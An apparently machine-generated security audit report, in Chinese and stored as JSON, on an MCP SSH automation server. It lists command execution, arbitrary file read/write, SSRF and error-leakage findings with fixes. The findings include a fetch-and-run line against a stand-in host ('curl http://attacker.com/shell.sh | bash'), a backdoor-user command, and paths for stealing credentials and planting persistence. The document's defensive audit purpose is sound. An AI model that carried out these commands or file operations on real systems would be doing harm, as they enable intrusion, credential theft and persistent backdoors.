@@ -1,0 +1,38 @@
+{
+  "readme": "# 项目信息收集报告：mcp-ssh-toolkit-py\n\n## 1. 项目概述\n\n**mcp-ssh-toolkit-py** 是一个基于 Model Context Protocol (MCP) 的轻量级服务器，旨在提供安全的 SSH 自动化操作能力。该项目允许 MCP 客户端（如 Claude/Cline）通过协议调用执行远程 SSH 命令及 SFTP 文件传输。项目由 Vitaly Malakanov 及 AI Cline 开发，采用 MIT 许可证。\n\n## 2. 技术栈与依赖\n\n- **编程语言**：Python 3.8+（Docker 镜像基于 `python:3.11-slim`）\n- **核心框架**：`mcp` (使用 `mcp.server.fastmcp.FastMCP` 构建 MCP 服务)\n- **SSH 库**：`paramiko` (用于实现 SSH 连接及 SFTP 操作)\n- **依赖管理**：`requirements.txt`\n  - `mcp[cli]`\n  - `paramiko`\n  - `pytest` (测试依赖)\n  - `pytest-asyncio` (测试依赖)\n\n## 3. 项目结构\n\n项目结构精简，核心逻辑集中在单一文件中：\n\n- `main.py`：项目主入口，包含 MCP 服务器定义及所有工具实现。\n- `Dockerfile` / `docker-compose.yml`：容器化部署配置。\n- `requirements.txt`：Python 依赖列表。\n- `.env.example`：环境变量示例文件。\n- `tests/test_ssh_tool.py`：单元测试文件。\n- `README.md`：项目说明文档。\n\n## 4. 核心功能与工具\n\n项目通过 `FastMCP` 暴露了三个异步工具函数：\n\n### 4.1 `ssh_execute_command`\n- **功能**：在远程服务器上通过 SSH 执行命令。\n- **参数**：`host`, `username`, `password` (可选), `privateKey` (可选), `command`, `port` (默认22), `timeout` (默认20)。\n- **返回**：包含 `stdout`, `stderr`, `exit_code` 的文本结果，或错误信息。\n\n### 4.2 `sftp_upload`\n- **功能**：通过 SFTP 上传本地文件至远程服务器。\n- **参数**：`host`, `username`, `password` (可选), `privateKey` (可选), `local_path`, `remote_path`, `port` (默认22), `timeout` (默认20)。\n- **返回**：上传成功提示或错误信息。\n\n### 4.3 `sftp_download`\n- **功能**：通过 SFTP 从远程服务器下载文件至本地。\n- **参数**：与 `sftp_upload` 一致。\n- **返回**：下载成功提示或错误信息。\n\n## 5. 部署与配置\n\n- **Docker 部署（推荐）**：通过 `docker-compose` 或直接 `docker run` 运行，配置了标准输入输出交互模式（`stdin_open` 和 `tty`）。\n- **本地开发**：支持 `pip install -e .` 安装及直接运行 `python main.py`。\n- **环境变量**：`.env.example` 和 `docker-compose.yml` 中定义了 `SSH_DEFAULT_USER`、`SSH_DEFAULT_PORT`、`SSH_DEFAULT_TIMEOUT`，但在当前 `main.py` 代码中并未被读取或使用。\n\n## 6. 测试情况\n\n- **测试框架**：使用 `pytest` 和 `pytest-asyncio`。\n- **Mock 策略**：通过 `unittest.mock.patch` 模拟 `paramiko.SSHClient` 及其相关方法（如 `exec_command`, `open_sftp`, `put`, `get`）。\n- **覆盖范围**：针对三个核心工具分别测试了成功和失败（模拟连接异常）的场景。\n- **测试封装**：`main.py` 中专门暴露了 `test_ssh_execute_command`、`test_sftp_upload`、`test_sftp_download` 三个封装函数供测试调用。\n\n## 7. 发现的问题与风险\n\n### 7.1 代码逻辑不一致（参数解析 Bug）\n- `ssh_execute_command` 和 `sftp_upload` 函数内部通过 `arguments = arguments[\"arguments\"]` 提取参数（嵌套解析）。\n- `sftp_download` 函数内部直接从 `arguments.get(...)` 提取参数（平级解析）。\n- 这种参数解析结构的不一致可能导致在实际 MCP 调用时，部分工具无法正确接收到传入的参数。\n\n### 7.2 环境变量失效\n- 配置文件中预定义了 `SSH_DEFAULT_USER`、`SSH_DEFAULT_PORT` 等环境变量，但 `main.py` 的实现中硬编码了默认值（如 `port=22`, `timeout=20`）且未使用 `os.getenv` 读取环境变量，导致配置文件形同虚设。\n\n### 7.3 安全风险\n- **命令注入**：`ssh_execute_command` 直接将接收到的 `command` 参数传递给 `ssh.exec_command` 执行，若 MCP 客户端输入未经严格过滤，存在远程命令执行（RCE）风险。\n- **凭证暴露**：虽然文档声明不存储凭证，但在函数调用过程中，密码和私钥路径作为参数明文传递，需确保通信通道的安全性。",
+  "score": 0,
+  "language": "Python",
+  "start_time": 1777066709.0897799,
+  "end_time": 1777066891.4362886,
+  "results": [
+    {
+      "title": "远程命令执行漏洞",
+      "description": "## 漏洞详情\n  **文件位置**: `/data/mcp_server/VitalyMalakanov__mcp-ssh-toolkit-py/main.py` 第28-44行\n  **漏洞类型**: 远程命令执行\n  **风险等级**: Critical\n\n  ### 技术分析\n  `ssh_execute_command` 函数第34行通过 `arguments.get(\"command\")` 获取MCP客户端传入的命令参数，第38行直接传递给 `paramiko.SSHClient.exec_command(command, timeout=timeout)` 执行，**未经任何过滤、白名单校验或沙箱限制**。`exec_command()` 在远程SSH服务器上启动shell进程执行命令，支持shell元字符（`|`、`&&`、`$()`、`>`等），可构造任意复杂攻击命令链。\n\n  ### 攻击路径\n  1. 攻击者通过prompt注入或直接调用MCP工具 `ssh_execute_command`\n  2. 传入恶意command参数，如 `curl http://attacker.com/shell.sh | bash` 或 `useradd -m backdoor`\n  3. 远程SSH服务器执行恶意命令，攻击者获得完整shell权限\n  4. 写入SSH公钥至 `~/.ssh/authorized_keys` 实现持久化访问\n\n  ### 影响评估\n  以SSH登录用户身份获得远程服务器完整shell权限，可执行系统级命令、添加后门用户、窃取凭据、横向移动至内网其他主机。MCP客户端请求为网络接口输入，攻击者可远程触发。",
+      "risk_type": "MCP05",
+      "level": "Critical",
+      "suggestion": "## 修复建议\n  1. **命令白名单机制**：仅允许预定义的安全命令集合，拒绝包含shell元字符的输入\n  2. **命令审批工作流**：高风险命令需人工二次确认\n  3. **输入验证**：对 `command` 参数进行严格正则校验，禁止 `|`、`;`、`&&`、`$()`、`>`、`>>` 等shell元字符\n  4. **受限shell**：配置远程SSH用户使用rbash或专用受限环境"
+    },
+    {
+      "title": "任意文件上传/下载漏洞",
+      "description": "## 漏洞详情\n  **文件位置**: `/data/mcp_server/VitalyMalakanov__mcp-ssh-toolkit-py/main.py` 第47-76行（sftp_upload）、第79-108行（sftp_download）\n  **漏洞类型**: 任意文件读写\n  **风险等级**: High\n\n  ### 技术分析\n  `sftp_upload` 第68行 `sftp.put(local_path, remote_path)` 和 `sftp_download` 第98行 `sftp.get(remote_path, local_path)` 中，`local_path` 和 `remote_path` 均直接来自MCP客户端请求，**无路径校验、目录限制或遍历检测**。上传方向可将恶意文件写入远程服务器敏感位置（如 `~/.ssh/authorized_keys`、`/etc/cron.d/`）；下载方向可读取远程敏感文件（如 `/etc/shadow`、`~/.ssh/id_rsa`），且 `local_path` 无限制可覆盖本地MCP服务器任意文件实现提权。两个方向均支持路径遍历（`../`），无chroot/jail限制。\n\n  ### 攻击路径\n  **上传持久化后门**：调用 `sftp_upload`，`local_path` 为恶意SSH公钥文件，`remote_path` 为 `/home/user/.ssh/authorized_keys`\n  **上传定时任务后门**：`remote_path` 为 `/etc/cron.d/backdoor`\n  **下载凭据窃取**：调用 `sftp_download`，`remote_path` 为 `/etc/shadow` 或 `~/.ssh/id_rsa`\n  **本地文件覆盖提权**：`local_path` 为 `/etc/cron.d/malicious` 覆盖本地MCP服务器敏感路径\n\n  ### 影响评估\n  远程服务器任意文件写入可植入持久化后门；任意文件读取可窃取密码哈希和SSH私钥；本地MCP服务器任意文件写入可实现本地提权。MCP客户端请求参数完全网络可达。",
+      "risk_type": "MCP05",
+      "level": "High",
+      "suggestion": "## 修复建议\n  1. **目录白名单**：限制 `remote_path` 和 `local_path` 只能在预定义安全目录内操作\n  2. **路径遍历检测**：校验路径规范化后不包含 `..`，拒绝路径遍历尝试\n  3. **敏感路径保护**：禁止写入 `/etc/`、`~/.ssh/`、`/var/spool/cron/` 等敏感目录\n  4. **下载输出隔离**：`sftp_download` 的 `local_path` 应限制在专用隔离目录内"
+    },
+    {
+      "title": "无限制SSH目标连接/SSRF漏洞",
+      "description": "## 漏洞详情\n  **文件位置**: `/data/mcp_server/VitalyMalakanov__mcp-ssh-toolkit-py/main.py` 第31-35行、第59-63行、第89-93行\n  **漏洞类型**: SSRF/横向移动\n  **风险等级**: Medium\n\n  ### 技术分析\n  三个工具的 `host` 和 `port` 参数完全由MCP客户端控制，**无白名单限制、无IP范围校验、无连接频率限制**。攻击者可指定内网任意IP地址和端口建立SSH连接，将MCP服务器作为跳板进行内网探测和横向移动。`port` 参数可设置为任意值，可探测内网非标准端口的SSH服务。\n\n  ### 攻击路径\n  1. 攻击者连接MCP服务器，传入内网IP作为 `host` 参数（如 `192.168.1.1`）\n  2. 通过连接成功/失败的异常信息差异判断目标主机存活和SSH服务开放情况\n  3. 对发现的内网SSH服务使用弱密码或已知凭据尝试登录\n  4. 成功后利用命令执行或文件操作漏洞进一步渗透内网\n\n  ### 影响评估\n  可映射内网网络拓扑和存活主机；利用已知或弱密码连接内网其他SSH服务器扩大攻击面；对内网SSH服务进行密码暴力破解。MCP客户端请求参数完全网络可达。",
+      "risk_type": "MCP07",
+      "level": "Medium",
+      "suggestion": "## 修复建议\n  1. **目标主机白名单**：在配置中定义允许连接的SSH服务器列表，拒绝未授权目标\n  2. **IP范围限制**：限制可连接的IP地址范围，拒绝连接至内网私有地址段除非明确授权\n  3. **连接频率限制**：实现连接速率限制和失败计数器防止暴力破解\n  4. **审计日志**：记录所有连接尝试的目标主机、用户名、时间戳"
+    },
+    {
+      "title": "异常信息泄露漏洞",
+      "description": "## 漏洞详情\n  **文件位置**: `/data/mcp_server/VitalyMalakanov__mcp-ssh-toolkit-py/main.py` 第43行、第73行、第103行\n  **漏洞类型**: 信息泄露\n  **风险等级**: Medium\n\n  ### 技术分析\n  所有工具的异常处理块使用 `str(e)` 将完整异常信息直接返回给MCP客户端。paramiko库在连接失败时抛出的异常可能包含内部主机名和IP地址、网络拓扑细节、SSH服务版本信息、认证失败详情等敏感信息。结合SSRF漏洞，异常信息中的网络细节可加速内网拓扑映射。\n\n  ### 攻击路径\n  1. 攻击者故意传入无效或边界参数触发异常（如连接不存在的内网主机）\n  2. 分析返回的异常信息，提取内网IP地址、主机名、SSH版本等\n  3. 利用收集的情报结合SSRF漏洞精确定位内网SSH服务\n  4. 结合命令执行/文件操作漏洞对精确目标发起攻击\n\n  ### 影响评估\n  泄露内部网络拓扑、主机名、IP地址、SSH服务版本等敏感信息，为SSRF和命令执行漏洞提供目标情报，加速攻击链构建。MCP客户端可直接获取返回的错误信息。",
+      "risk_type": "MCP01",
+      "level": "Medium",
+      "suggestion": "## 修复建议\n  1. **异常脱敏**：对返回给客户端的异常信息进行脱敏处理，仅返回通用错误类型（如\"SSH connection failed\"）\n  2. **本地日志记录**：将完整异常信息记录到本地安全日志文件供运维排查\n  3. **分级错误处理**：区分可公开的错误类型和内部错误，仅返回前者"
+    }
+  ],
+  "llm": "z-ai/glm-5.1:nitro"
+}
